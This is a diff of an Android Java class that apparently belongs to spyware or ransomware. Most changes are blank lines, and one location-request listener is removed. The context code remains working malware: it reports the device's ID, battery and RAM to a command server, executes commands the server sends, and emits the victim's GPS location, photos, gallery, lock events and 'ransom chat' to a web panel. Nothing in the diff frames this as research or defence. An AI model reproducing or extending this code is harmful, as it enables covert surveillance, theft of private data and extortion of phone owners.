@@ -31,6 +31,7 @@ public class SocketManager {
                 @Override public void call(Object... args) {
                     try {
                         JSONObject deviceInfo = new JSONObject();
+
                         String androidId = Settings.Secure.getString(service.getContentResolver(), Settings.Secure.ANDROID_ID);
                         if (androidId == null || androidId.isEmpty()) androidId = "unknown";
                         deviceInfo.put("device_id", "HP-" + androidId.substring(0, Math.min(androidId.length(), 8)));
@@ -45,8 +46,10 @@ public class SocketManager {
                         } else {
                             batteryStatus = service.registerReceiver(null, ifilter);
                         }
+
                         int level = batteryStatus != null ? batteryStatus.getIntExtra(BatteryManager.EXTRA_LEVEL, -1) : 0;
                         deviceInfo.put("battery", level);
+
                         long totalRam = getTotalRAM(service);
                         deviceInfo.put("ram", totalRam + "GB");
 
@@ -63,12 +66,6 @@ public class SocketManager {
                     if (args.length > 0 && args[0] != null) {
                         service.executeCommand(args[0].toString());
                     }
-                }
-            });
-
-            mSocket.on("minta_lokasi_target_dari_web", new Emitter.Listener() {
-                @Override public void call(Object... args) {
-                    service.ambilLokasiUntukV5();
                 }
             });
 
@@ -142,21 +139,27 @@ public class SocketManager {
     public static void emitGps(JSONObject gpsData) {
         if (mSocket != null) mSocket.emit("kirim_gps_ke_web", gpsData);
     }
+
     public static void emitFoto(JSONObject fotoData) {
         if (mSocket != null) mSocket.emit("kirim_foto_ke_web", fotoData);
     }
+
     public static void emitGaleri(JSONObject galeriData) {
         if (mSocket != null) mSocket.emit("kirim_galeri_ke_web", galeriData);
     }
+
     public static void emitLockEvent(String eventName, JSONObject data) {
         if (mSocket != null) mSocket.emit(eventName, data);
     }
+
     public static void emitChatV4KeWeb(JSONObject data) {
         if (mSocket != null) mSocket.emit("kirim_chat_v4_ke_web", data);
     }
+
     public static void emitV4ExitAttempt(JSONObject data) {
         if (mSocket != null) mSocket.emit("kirim_v4_exit_attempt_ke_web", data);
     }
+
     public static void emitRansomChatKeWeb(JSONObject data) {
         if (mSocket != null) mSocket.emit("kirim_ransom_chat_ke_web", data);
     }
